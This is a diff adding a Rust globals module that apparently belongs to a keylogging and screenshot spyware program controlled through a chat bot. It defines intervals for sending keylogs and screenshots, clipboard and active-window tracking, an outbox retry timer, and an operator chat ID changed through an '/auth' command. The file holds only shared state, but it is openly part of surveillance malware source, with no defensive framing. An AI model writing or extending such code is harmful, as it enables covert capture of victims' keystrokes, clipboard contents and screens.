@@ -1,0 +1,92 @@
+//! Mutable process-wide runtime state (the Python module globals).
+
+use chrono::{DateTime, Local};
+use std::sync::atomic::{AtomicBool, AtomicU64, Ordering};
+use std::sync::{Mutex, OnceLock};
+use std::time::Instant;
+
+pub const DEFAULT_SCREENSHOT_INTERVAL: u64 = 30;
+pub const DEFAULT_KEYLOG_SEND_INTERVAL: u64 = 120;
+pub const DEFAULT_OUTBOX_RETRY_INTERVAL: u64 = 60;
+pub const MAX_AUTH_ATTEMPTS: u32 = 10;
+
+pub struct Globals {
+    pub chat_id: Mutex<String>,
+    pub paused: AtomicBool,
+    pub screenshot_interval: AtomicU64,
+    pub keylog_send_interval: AtomicU64,
+    pub outbox_retry_interval: AtomicU64,
+    pub last_clipboard: Mutex<String>,
+    pub last_window: Mutex<String>,
+    pub auth_failed: Mutex<u32>,
+    pub auth_lock: Mutex<()>,
+    pub outbox_pending_lock: Mutex<()>,
+    pub clipboard_busy: AtomicBool,
+    pub window_cache: Mutex<Option<(Instant, (String, String, bool))>>,
+    pub session_start: DateTime<Local>,
+    pub http: reqwest::blocking::Client,
+}
+
+static GLOBALS: OnceLock<Globals> = OnceLock::new();
+
+pub fn g() -> &'static Globals {
+    GLOBALS.get_or_init(|| Globals {
+        chat_id: Mutex::new(crate::config::CHAT_ID.to_string()),
+        paused: AtomicBool::new(false),
+        screenshot_interval: AtomicU64::new(DEFAULT_SCREENSHOT_INTERVAL),
+        keylog_send_interval: AtomicU64::new(DEFAULT_KEYLOG_SEND_INTERVAL),
+        outbox_retry_interval: AtomicU64::new(DEFAULT_OUTBOX_RETRY_INTERVAL),
+        last_clipboard: Mutex::new(String::new()),
+        last_window: Mutex::new(String::new()),
+        auth_failed: Mutex::new(0),
+        auth_lock: Mutex::new(()),
+        outbox_pending_lock: Mutex::new(()),
+        clipboard_busy: AtomicBool::new(false),
+        window_cache: Mutex::new(None),
+        session_start: Local::now(),
+        http: reqwest::blocking::Client::builder()
+            .build()
+            .unwrap_or_else(|_| reqwest::blocking::Client::new()),
+    })
+}
+
+/// Current chat id (mutated by `/auth`).
+pub fn chat_id() -> String {
+    g().chat_id.lock().unwrap().clone()
+}
+
+pub fn set_chat_id(value: &str) {
+    *g().chat_id.lock().unwrap() = value.to_string();
+}
+
+pub fn is_paused() -> bool {
+    g().paused.load(Ordering::SeqCst)
+}
+
+pub fn set_paused(value: bool) {
+    g().paused.store(value, Ordering::SeqCst);
+}
+
+pub fn screenshot_interval() -> u64 {
+    g().screenshot_interval.load(Ordering::SeqCst)
+}
+
+pub fn keylog_send_interval() -> u64 {
+    g().keylog_send_interval.load(Ordering::SeqCst)
+}
+
+pub fn outbox_retry_interval() -> u64 {
+    g().outbox_retry_interval.load(Ordering::SeqCst)
+}
+
+pub fn set_screenshot_interval(v: u64) {
+    g().screenshot_interval.store(v, Ordering::SeqCst);
+}
+
+pub fn set_keylog_send_interval(v: u64) {
+    g().keylog_send_interval.store(v, Ordering::SeqCst);
+}
+
+pub fn set_outbox_retry_interval(v: u64) {
+    g().outbox_retry_interval.store(v, Ordering::SeqCst);
+}
